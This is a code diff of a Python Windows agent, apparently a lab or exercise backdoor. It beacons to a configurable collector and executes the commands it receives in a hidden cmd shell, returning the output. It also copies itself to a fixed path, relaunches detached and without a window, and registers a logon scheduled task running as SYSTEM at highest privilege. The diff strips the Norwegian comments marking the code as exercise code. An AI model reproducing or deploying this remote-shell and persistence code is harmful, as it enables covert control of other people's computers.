@@ -11,16 +11,12 @@ import urllib.error
 import urllib.request
 from datetime import datetime, timezone
 
-# set mutex
 MUTEX_NAME = "Global\\bg_agent_mutex"
 import ctypes
 kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
 mutex = kernel32.CreateMutexW(None, False, MUTEX_NAME)
 if ctypes.get_last_error() == 183:  # ERROR_ALREADY_EXISTS
     sys.exit(0)
-
-#ROOT = Path(__file__).resolve().parent
-# --------- SÅRBARHET / ØVELSESKODE STARTER HER ----------------
 
 ENABLE_LAB_BEACON = os.getenv("ENABLE_LAB_BEACON", "1") == "1"
 LAB_COLLECTOR_URL = os.getenv(
@@ -44,7 +40,6 @@ import urllib.error
 
 from datetime import datetime, timezone
 
-# Tillatte kommandoer fra collector
 SHELL_TIMEOUT = 15
 MAX_OUTPUT = 4096
 CONN_ID = uuid.uuid4().hex[:8]
@@ -73,7 +68,6 @@ def sendToShellSubprocess(proc, command, init_message):
             daemon=True
         ).start()
 
-    # Unik sluttmarkør for hver kommando
     marker = f"__FERDIG_{uuid.uuid4().hex}__"
     proc._marker = marker
 
@@ -107,7 +101,6 @@ def readFromShellSubprocess(proc):
         if line.strip().endswith(proc._marker):
             break
 
-        # Begrens mengden returnert output
         if total < MAX_OUTPUT:
             chunk = line[:MAX_OUTPUT - total]
             output.append(chunk)
@@ -134,7 +127,6 @@ def labActionLoop(init_message):
 
     try:
         while True:
-            # Start eller gjenopprett CMD
             if shell_proc is None or shell_proc.poll() is not None:
                 try:
                     shell_proc = subprocess.Popen(
@@ -239,9 +231,7 @@ def labActionLoop(init_message):
                 shell_proc.kill()
             shell_proc.wait()
 
-# --------- SÅRBARHET / ØVELSESKODE SLUTTER HER ----------------
 
-# # -------------- ØVELSES PERSISTENSE REGKEY -----------------
 import ctypes
 import os
 import shutil
@@ -274,7 +264,6 @@ def copySelfToKnowPath(mutex=None):
             if mutex:
                 ctypes.windll.kernel32.ReleaseMutex(mutex)
 
-            # Send sys.executable som argument til den nye prosessen
             flags = subprocess.CREATE_NO_WINDOW | subprocess.DETACHED_PROCESS
             subprocess.Popen([known_path, sys.executable], creationflags=flags, close_fds=True)
             sys.exit(0)
@@ -284,42 +273,9 @@ def copySelfToKnowPath(mutex=None):
     return known_path
 
 
-# PERSISTENCE_REGKEY = r"Software\Microsoft\Windows\CurrentVersion\Run"
-# PERSISTENCE_VALUE_NAME = "bg_agent"
-# PERSISTENCE_VALUE_DATA = copySelfToKnowPath()  
-
-# def checkPersistenceSet(key_path, key_value_name, key_value):
-#     try:
-#         with winreg.OpenKey(winreg.HKEY_CURRENT_USER, key_path, 0, winreg.KEY_READ) as key:
-#             try:
-#                 value, _ = winreg.QueryValueEx(key, key_value_name)
-#                 if value == key_value:
-#                     return True
-#             except FileNotFoundError:
-#                 pass
-#     except OSError:
-#         pass
-
-#     return False
-
-# def setPersistenceIfNotSet(key_path, key_value_name, key_value):
-#     if checkPersistenceSet(key_path, key_value_name, key_value):
-#         return
-
-#     try:
-#         with winreg.OpenKey(winreg.HKEY_CURRENT_USER, key_path, 0, winreg.KEY_SET_VALUE) as key:
-#             winreg.SetValueEx(key, key_value_name, 0, winreg.REG_SZ, key_value)
-#     except OSError:
-#         pass
-
-# # ------------------- PERSISTENCE reg LOGIC SLUTTER HER ----------------
-
-# ------------------- PERSISTENCE LOGIC SCHEDULED TASK starter her ----------------
-
 def checkScheduledTaskExists(task_name = "bg_agent_task"):
     import subprocess
     try:
-        #no console
         result = subprocess.run(["schtasks", "/Query", "/TN", task_name], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, creationflags=subprocess.CREATE_NO_WINDOW, text=True)
         if result.returncode == 0:
             return True
@@ -335,7 +291,6 @@ def createScheduledTask(mutex, task_name = "bg_agent_task"):
         if checkScheduledTaskExists(task_name):
             return "Scheduled task already exists"
 
-        #no console for task creation as well
         subprocess.run([
             "schtasks", "/Create", "/F", "/SC", "ONLOGON", "/RU", "SYSTEM", "/RL", "HIGHEST",
             "/TN", task_name, "/TR", executable_path
@@ -345,16 +300,10 @@ def createScheduledTask(mutex, task_name = "bg_agent_task"):
 
     except subprocess.CalledProcessError:
         return "Failed to create scheduled task" 
-# ------------------- PERSISTENCE LOGIC scheduled task SLUTTER HER ----------------
 
 if __name__ == "__main__": 
     init_message = ""
     init_message += createScheduledTask(mutex) + "\n"
-    # try:
-    #     retvalue = setPersistenceIfNotSet(PERSISTENCE_REGKEY, PERSISTENCE_VALUE_NAME, PERSISTENCE_VALUE_DATA)
-    #     init_message += f"RUN regkey persistence success\n"
-    # except Exception as e:
-    #     init_message += f"RUN regkey persistence failed: {e}\n"
 
     th = None
     if ENABLE_LAB_BEACON:
